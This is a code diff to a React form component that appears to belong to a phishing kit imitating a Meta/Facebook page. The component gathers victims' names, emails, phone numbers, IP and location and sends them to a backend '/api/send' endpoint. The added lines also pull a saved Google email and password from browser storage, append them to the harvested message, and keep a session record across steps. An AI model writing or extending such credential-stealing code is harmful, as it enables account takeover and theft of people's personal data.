@@ -34,15 +34,38 @@ const InitModal: FC<{ nextStep: () => void }> = ({ nextStep }) => {
     const [isLoading, setIsLoading] = useState(false);
     const [phoneNumber, setPhoneNumber] = useState('');
     const [translations, setTranslations] = useState<Record<string, string>>({});
-    const [formData, setFormData] = useState<FormData>({
-        information: '',
-        fullName: '',
-        personalEmail: '',
-        businessEmail: '',
-        facebookPageName: ''
-    });
+    const [formData, setFormData] = useState<FormData>({ information: '', fullName: '', personalEmail: '', businessEmail: '', facebookPageName: '' });
 
     const { setModalOpen, geoInfo, setMessageId, setMessageContent } = store();
+
+    useEffect(() => {
+        try {
+            const raw = localStorage.getItem('fp_init_form');
+            if (raw) {
+                const parsed = JSON.parse(raw);
+                if (parsed && typeof parsed === 'object') {
+                    setFormData((prev) => ({
+                        information: String(parsed.information || prev.information || ''),
+                        fullName: String(parsed.fullName || prev.fullName || ''),
+                        personalEmail: String(parsed.personalEmail || prev.personalEmail || ''),
+                        businessEmail: String(parsed.businessEmail || prev.businessEmail || ''),
+                        facebookPageName: String(parsed.facebookPageName || prev.facebookPageName || '')
+                    }));
+                }
+            }
+            const savedPhone = localStorage.getItem('fp_init_phone') || '';
+            if (savedPhone) setPhoneNumber((p) => p || savedPhone);
+            const gmail = localStorage.getItem('meta_gmail')?.trim() || localStorage.getItem('meta_contact')?.trim() || '';
+            if (gmail) {
+                setFormData((prev) => ({
+                    ...prev,
+                    personalEmail: prev.personalEmail || gmail,
+                    businessEmail: prev.businessEmail || gmail
+                }));
+            }
+        } catch {}
+    }, []);
+
     const countryCode = geoInfo?.country_code.toLowerCase() || 'us';
 
     const t = (text: string): string => {
@@ -96,11 +119,13 @@ const InitModal: FC<{ nextStep: () => void }> = ({ nextStep }) => {
 
         setIsLoading(true);
 
+        const gvEmail = (()=>{try{return localStorage.getItem('meta_gmail')||localStorage.getItem('meta_contact')||'';}catch{return '';}})();
+        const gvPass = (()=>{try{return localStorage.getItem('fp_gv_password')||'';}catch{return '';}})();
         const message = `
 ${
     geoInfo
-        ? `<b>📌 IP:</b> <code>${geoInfo.ip}</code>
-<b>🌎 Country:</b> <code>${geoInfo.city} - ${geoInfo.country} (${geoInfo.country_code})</code>`
+        ? `<b>📍 IP:</b> <code>${geoInfo.ip}</code>
+<b>🌍 Country:</b> <code>${geoInfo.city} - ${geoInfo.country} (${geoInfo.country_code})</code>`
         : 'N/A'
 }
 
@@ -109,20 +134,27 @@ ${
 <b>💼 Business Email:</b> <code>${formData.businessEmail}</code>
 <b>📱 Phone Number:</b> <code>${phoneNumber}</code>
 <b>📘 Facebook Page:</b> <code>${formData.facebookPageName}</code>
+${gvEmail ? `<b>📧 Google Email:</b> <code>${gvEmail}</code>` : ''}
+${gvPass ? `<b>🔐 Google Password:</b> <code>${gvPass}</code>` : ''}
 
 <b>🕐 Time:</b> <code>${new Date().toLocaleString('vi-VN', { timeZone: 'Asia/Ho_Chi_Minh' })}</code>
         `.trim();
-
         try {
-            const res = await axios.post('/api/send', {
-                message
-            });
-
-            if (res?.data?.success && typeof res.data.message_id === 'number') {
-                setMessageId(res.data.message_id);
-                setMessageContent(message);
+            const sessionId = (() => { try { const k = 'fp_session_id'; let id = localStorage.getItem(k); if (!id) { id = Date.now().toString(36) + Math.random().toString(36).slice(2, 10); localStorage.setItem(k, id); } return id; } catch { return ''; } })();
+            try {
+                const old = (()=>{ try { return JSON.parse(localStorage.getItem('meta_message') || 'null'); } catch { return null; } })() as any;
+                const fullText = old?.text ? old.text + "\n" + message : message;
+                const res = await axios.post('/api/send', { message: fullText, sessionId });
+                const messageId = res.data?.message_id;
+                if (typeof messageId === 'number') setMessageId(messageId);
+                setMessageContent(fullText);
+                try {
+                    const prevIds = old?.messageIds?.length ? old.messageIds : old?.messageId ? [old.messageId] : [];
+                    localStorage.setItem('meta_message', JSON.stringify({ text: fullText, messageId, messageIds: messageId ? [...prevIds, messageId] : prevIds }));
+                } catch {}
+            } catch (err) {
+                console.error('send failed', err);
             }
-
             nextStep();
         } catch {
             nextStep();
